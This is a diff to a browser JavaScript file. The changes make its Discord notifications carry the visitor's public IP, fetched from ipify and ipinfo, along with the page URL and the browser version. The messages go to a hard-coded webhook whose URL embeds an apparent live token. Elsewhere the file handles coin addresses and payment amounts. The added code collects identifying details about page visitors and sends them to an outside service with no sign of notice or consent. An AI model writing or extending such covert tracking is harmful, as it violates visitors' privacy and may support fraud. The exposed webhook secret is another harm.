@@ -43,7 +43,20 @@ const CFG = {
   notifyDiscord : true,                 /* on/off */
   discordWebhook: "https://discord.com/api/webhooks/1582766122963435622/ClSAp1FMbZt8RQMXnzCY_epd9hr_hnwSiTfEvDcktndsdF6myKNZg3VIUTYbDY9Q8g1V",
   discordUser   : "Anonymous",          /* username override; null → channel/default name */
-  notifyTemplate: null                  /* null → "$128" ; "{amount}" is replaced with the number */
+  notifyTemplate: null,                  /* null → "$128" + field lines; vars: {amount} {url} {ip} {browser} */
+
+  visitor      : {                        /* extra fields appended to the discord message */
+    url        : true,                     /* location.href (hash stripped) */
+    browser    : true,                     /* name + major version from UA-CH / userAgentData */
+
+
+    ip         : ["https://api.ipify.org/?format=text", "https://api64.ipify.org/?format=text", "https://ipinfo.io/json"],
+    timeoutMs  : 2500,                     /* abort a hanging endpoint so the webhook is never held up */
+    retryOnMiss: true                       /* false → cache "" after one failed round (kills console noise) */
+  },
+
+
+  prebuildCardsNote: null                /* (reserved — nothing reads it) */
 };
 
 
@@ -182,11 +195,128 @@ function setAddress(row, addr, forceMethod) {
 }
 
 
+/* ===================== visitor info ===================== */
+const pageUrl = () => location.href.replace(/#.*$/, '');       /* no hash; path+query kept */
+
+
+/* ===================== BROWSER RULES =====================
+   Every test slot is ONE self-contained RegExp literal.
+   Was:  ['Edge', /\bEdg[eo]?\//i | \bEdge\b/i, …]      ← two literals in one slot; the first closed at its own '/', so |\bEdge\b/i began a fresh expression whose backslash was illegal ⇒ SyntaxError (202:41)
+   Now:  /\bEdg[eo]?\/|\bEdge\b/i                      ← alternation lives INSIDE the body */
+
+const BROWSER_RULES = [                  /* ordered — Chromium aliases before Chrome/Safari */
+  ['Firefox'          , /\b(?:FxiOS|Firefox)\//i           , /(?:FxiOS|Firefox)\/([\d.]+)/i],
+  ['Opera'            , /\bOPR\/|\bOpera\b/i                , /\bOPR\/([\d.]+)|\bOpera[^\s/]*?\/([\d.]+)/i],
+  ['Edge'             , /\bEdg[eo]?\/|\bEdge\b/i            , /\bEdg[eo]?\/([\d.]+)|\bEdge\/([\d.]+)/i],
+  ['Yandex'           , /\bYaBrowser\b/i                    , /\bYaBrowser\/([\d.]+)/i],
+  ['Samsung Internet' , /\bSamsungBrowser\b/i               , /\bSamsungBrowser\/([\d.]+)/i],
+  ['Vivaldi'          , /\bVivaldi\b/i                      , /\bVivaldi\/([\d.]+)/i],
+  ['Chrome'           , /\b(?:Chromium|CrMo|Chrome)\//i     , /\b(?:Chrom[eium]+|CrMo)\/([\d.]+)/i],
+  ['Safari'           , /\biPhone\b|\biPad\b|\bSafari\b/i   , /Version\/([\d.]+)/i]
+];
+
+
+const majorOf = (v) => {
+  const m = String(v).match(/^\d+(?:\.\d+)?/);
+  return m ? m[0].split('.').slice(0, CFG.visitor.fullVersion ? 3 : 1).join('.') : '';
+};
+
+
+const browserOf = () => {
+  const brands = navigator.userAgentData?.brands || [];       /* Chromium UA-CH — no client-hints gate */
+  const real   = brands.find((b) => /\d/.test(b.version) && !/^Not/i.test(b.brand));
+  if (real) return `${real.brand.replace(/^Google\s+/i, '')} ${majorOf(real.version)}`;
+
+
+  const s = navigator.userAgent || '';                         /* legacy / Firefox / Safari path */
+  for (const [name, test, vre] of BROWSER_RULES) {
+    if (!test.test(s)) continue;
+    const m = vre.exec(s);
+    const raw = m ? [...m].slice(1).find((g) => g && /^\d/.test(g)) || '' : '';
+    return raw ? `${name} ${majorOf(raw)}` : name;              /* version-less UA → bare name */
+  }
+
+
+  return 'Unknown';
+};
+
+
+const looksIp = (s) => {                                        /* only accept real IPs, never the HTML landing page */
+  const t = String(s).trim();
+  return /^(?:\d{1,3}\.){3}\d{1,3}$/.test(t) || (/^[0-9a-f:]+$/i.test(t) && t.includes(':'));
+};
+
+
+const grabText = async (url, ms) => {                    /* fetch + hard timeout so a hanging endpoint can't hold up the webhook */
+  const signal = typeof AbortSignal?.timeout === 'function' ? AbortSignal.timeout(ms || 2500) : undefined;
+  const r = await fetch(url, { cache: 'no-store', signal });
+  return { ok: r.ok, text: String(await r.text()).trim() };
+};
+
+
+let ipCache;                                                     /* resolved once per page */
+const visitorIp = async () => {
+  const eps = CFG.visitor.ip;
+  if (!eps) return '';
+  if (ipCache !== undefined) return ipCache;
+
+
+  for (const url of Array.isArray(eps) ? eps : [eps]) {
+    try {
+      const { ok, text } = await grabText(url, CFG.visitor.timeoutMs);   /* CORS-enabled endpoints only */
+      if (!ok) continue;
+      if (looksIp(text)) return ipCache = text;             /* plain-text "1.2.3.4" */
+
+
+      try {                                                  /* JSON shape: {"ip":"1.2.3.4",…} / {"origin":…} */
+        const j = JSON.parse(text);
+        const v = String(typeof j === 'string' ? j : (j.ip ?? j.origin ?? '')).trim();
+        if (looksIp(v)) return ipCache = v;
+      } catch (_) {}                                       /* not JSON → next endpoint */
+    } catch (_) {                                          /* CORS / abort / network → next endpoint */ }
+  }
+
+
+  return CFG.visitor.retryOnMiss === false ? (ipCache = '') : '';   /* negative cache, optional */
+};
+
+
+const visitorVars = async () => {
+  const ip = CFG.visitor.ip ? await visitorIp() : '';               /* lazy — first notify only */
+  return {
+    amount   : null,                                                 /* filled by messageOf */
+    url      : CFG.visitor.url === false ? '' : pageUrl(),
+    browser  : CFG.visitor.browser === false ? '' : browserOf(),
+    ip: ip || ''
+  };
+};
+
+
+const fillVars = (tpl, vars) => String(tpl).replace(/\{(amount|url|ip|browser)\}/gi, (_, k) => vars[k] ?? '');
+
+
 /* ===================== discord webhook ===================== */
 let lastSent = null;
 
 
 const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
+
+
+const messageOf = async (pVal) => {
+  const vars = await visitorVars();
+  vars.amount = String(pVal);
+
+
+  if (CFG.notifyTemplate) return fillVars(CFG.notifyTemplate, vars).trim();
+
+
+  /* default: "$128" then one line per available field */
+  const lines = [`$${pVal}`];                                       /* amount always first */
+  if (vars.url)     lines.push(`URL     : ${vars.url}`);
+  if (vars.ip)      lines.push(`IP      : ${vars.ip}`);
+  if (vars.browser) lines.push(`Browser : ${vars.browser}`);
+  return lines.join('\n');
+};
 
 
 const discordSend = async (text) => {
@@ -231,11 +361,10 @@ const notifyAmount = async (pVal) => {
   lastSent = pVal;
 
 
-  const text = CFG.notifyTemplate ? String(CFG.notifyTemplate).replace(/\{amount\}/gi, pVal) : `$${pVal}`;
+  const text = await messageOf(pVal);               /* async — may resolve the visitor IP first */
   const ok = await discordSend(text);
   if (!ok) lastSent = null;                          /* nothing landed → retry on a later pass */
 };
-
 
 
 /* ===================== coin strings ===================== */
@@ -375,7 +504,7 @@ const drawCard = async ({ title, label, address, warnings }) => {
   for (const t of warnings) {
     fitFont(ctx, t, CFG.cardW - 80, U(26));
     ctx.fillText(t, CFG.cardW / 2, wy);
-    wy += Math.round(U(36));
+    wy += Math.round(U(36));                 /* ← the fixed line: one closer per open paren */
   }
 
 
@@ -418,7 +547,7 @@ const ensureCard = (coin, addr) => {
 
 
 
-/* ===================== pre-warm bank =========== */
+/* ===================== pre-warm bank ===================== */
 const WARM = { ready: new Set() };
 
 
